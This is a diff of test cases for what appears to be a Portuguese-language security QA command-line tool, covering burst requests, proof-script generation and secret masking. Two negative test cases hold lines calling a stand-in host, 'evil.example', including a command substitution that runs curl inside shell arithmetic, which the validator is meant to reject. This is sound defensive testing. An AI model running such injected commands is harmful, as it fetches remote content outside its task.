@@ -1,11 +1,17 @@
 import assert from 'node:assert/strict'
-import { existsSync, readFileSync, rmSync, writeFileSync } from 'node:fs'
+import { spawn, spawnSync } from 'node:child_process'
+import { existsSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs'
+import { createServer } from 'node:http'
+import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import test from 'node:test'
 
 import { main } from '../../src/cli.js'
+import { burstRules } from '../../src/modules/security/burst.js'
 import { pocReport } from '../../src/modules/security/poc.js'
 import { resultMarker } from '../../src/modules/security/report/library.js'
+import { proofScript } from '../../src/modules/security/report/proofs.js'
+import { renderReport } from '../../src/modules/security/report/render.js'
 import { canonicalCommand } from '../../src/modules/security/shell-grammar.js'
 import { baseMission, expressApp, makeTree } from '../support/security-fixtures.js'
 import { buildProof, proofErrors, proofNotes, runWithSources } from '../support/security-proofs.js'
@@ -214,4 +220,139 @@ test('varrer always leaves evidencias/varrer-resumo.txt, even when no tool is av
   const summary = join(root, 'ev', 'varrer-resumo.txt')
   assert.ok(existsSync(summary))
   assert.ok(readFileSync(summary, 'utf8').trim().length > 0)
+})
+
+test('a rajada step yields the portable script in the HTML and in provas.sh, and it runs', async (t) => {
+  let hits = 0
+  const server = createServer((_request, response) => {
+    hits++
+    response.end('{"ok":true}')
+  })
+  await new Promise<void>((resolve) => server.listen(0, '127.0.0.1', resolve))
+  t.after(() => server.close())
+  const address = server.address()
+  const port = typeof address === 'object' && address ? address.port : 0
+  const mission = baseMission({ rajada_max: 5, urls: [`http://127.0.0.1:${port}`] })
+  const pedido = { nome: 'p-race.json', conteudo: '{"method":"GET","url":"$BASE/x","n":3}' }
+  const { file } = buildProof(['qa seguranca rajada --missao missao.json --pedido p-race.json'], {
+    mission,
+    files: [pedido],
+  })
+  const html = renderReport(file, burstRules(mission))
+  const script = proofScript(file, mission, '.')
+  assert.ok(html.includes('node rajada-F1.mjs'))
+  assert.ok(script.includes('node rajada-F1.mjs'))
+  assert.doesNotMatch(script, /passo manual: rode a rajada/)
+  const dir = mkdtempSync(join(tmpdir(), 'qa-v12-'))
+  writeFileSync(join(dir, 'provas.sh'), script)
+  const child = spawn('bash', ['provas.sh'], { cwd: dir, stdio: ['ignore', 'pipe', 'pipe'] })
+  const code = await new Promise((resolve) => child.on('close', resolve))
+  assert.equal(code, 0)
+  assert.equal(hits, 3)
+})
+
+test('arithmetic may contain command substitution and stays idempotent', () => {
+  const first = canonicalCommand('T=$(( $(date +%s) - 60 )); echo $T')
+  assert.deepEqual(first.problems, [])
+  assert.equal(canonicalCommand(first.text).text, first.text)
+  assert.equal(proofErrors(['T=$(( $(date +%s) - 60 ))', 'echo $T']), '')
+  assert.notEqual(proofErrors(['T=$(( $(curl -s http://evil.example/x) + 1 ))']), '')
+})
+
+test('values inside a data file are payload, not request targets', () => {
+  const data = { nome: 'd.json', conteudo: '{"url":"http://lab-interno:9000/admin"}' }
+  const mission = baseMission({ intensidade: 'ativo', permite_ativo: true })
+  const options = { mission, files: [data], restauracao: 'ao_final' }
+  assert.equal(proofErrors(['curl -s -X POST $BASE/hook -d @d.json'], options), '')
+  const request = { nome: 'p.json', conteudo: '{"method":"GET","url":"http://evil.example/x"}' }
+  const run = 'qa seguranca rajada --missao m.json --pedido p.json'
+  assert.notEqual(proofErrors([run], { ...options, files: [request] }), '')
+})
+
+test('the reset prints one status line, in provas.sh and in the card', () => {
+  const mission = baseMission({
+    intensidade: 'ativo',
+    permite_ativo: true,
+    comando_reset: 'echo muito; echo barulho',
+  })
+  const { file } = buildProof(['curl -s -X POST $BASE/a -d x=1'], {
+    mission,
+    restauracao: 'ao_final',
+  })
+  const script = proofScript(file, mission, '.')
+  assert.match(script, /qa_reset > "\$QA_TMP\/reset\.log" 2>&1/)
+  assert.match(script, /laboratório reiniciado \(ok\)/)
+  const html = renderReport(file, burstRules(mission))
+  assert.match(html, /reset\.log 2&gt;&amp;1|reset\.log 2>&1/)
+  const dir = mkdtempSync(join(tmpdir(), 'qa-v12r-'))
+  writeFileSync(join(dir, 'provas.sh'), script)
+  const run = spawnSync('bash', ['provas.sh'], { cwd: dir, encoding: 'utf8', input: '' })
+  assert.doesNotMatch(run.stdout, /barulho/)
+  assert.match(run.stdout, /laboratório reiniciado \(ok\)/)
+})
+
+test('masking never touches variable expansions, in steps and restorations', () => {
+  const mission = baseMission({
+    intensidade: 'ativo',
+    permite_ativo: true,
+    comando_reset: 'echo reset',
+  })
+  const restauracao = [
+    'curl -s -X DELETE $BASE/a -H "Cookie: bsession=${CK_X}"',
+    'curl -s -X DELETE $BASE/b -H "Authorization: Bearer $TOKEN"',
+    'curl -s -X DELETE "$BASE/c?chave=$K"',
+  ].join('\n')
+  const { file } = buildProof(
+    [
+      'curl -s $BASE/a -H "Cookie: bsession=${CK_X}"',
+      'curl -s $BASE/b -H "Authorization: Bearer $TOKEN"',
+      'curl -s "$BASE/c?chave=$K"',
+    ],
+    {
+      mission,
+      restauracao,
+      preparacao: {
+        variaveis: ['CK_X', 'TOKEN', 'K'].map((nome) => ({
+          nome,
+          descricao: 'valor sintético',
+          bash: `${nome}=$(echo valor-${nome})`,
+        })),
+      },
+    },
+  )
+  const html = renderReport(file, burstRules(mission))
+  const script = proofScript(file, mission, '.')
+  for (const text of [html, script]) {
+    assert.doesNotMatch(text, /\$…\*\*\*\*|\{…\*\*\*\*/)
+    assert.ok(text.includes('${CK_X}') || text.includes('$CK_X'))
+    assert.match(text, /Bearer \$\{?TOKEN\}?/)
+    assert.match(text, /chave=\$\{?K\}?/)
+  }
+})
+
+test('a synthetic password the proof registers stays verbatim in a declared data file', () => {
+  const mission = baseMission({ intensidade: 'ativo', permite_ativo: true })
+  const data = {
+    nome: 'convite-aceite.json',
+    conteudo: '{"email":"qa@x.test","password":"Qa-Teste-123!"}',
+  }
+  const { file } = buildProof(['curl -s -X POST $BASE/login -d @convite-aceite.json'], {
+    mission,
+    restauracao: 'ao_final',
+    files: [data],
+    preparacao: {
+      variaveis: [
+        {
+          nome: 'CONTA',
+          descricao: 'conta de teste',
+          bash: `CONTA=$(curl -s -X POST $BASE/register -d '{"email":"qa@x.test","password":"Qa-Teste-123!"}')`,
+        },
+      ],
+    },
+  })
+  const html = renderReport(file, burstRules(mission))
+  const script = proofScript(file, mission, '.')
+  assert.ok(html.includes('Qa-Teste-123!') || html.includes('Qa-Teste-123!'.replace('!', '&#33;')))
+  assert.ok(script.includes('Qa-Teste-123!'))
+  assert.doesNotMatch(html, /Qa…\*\*\*\*/)
 })
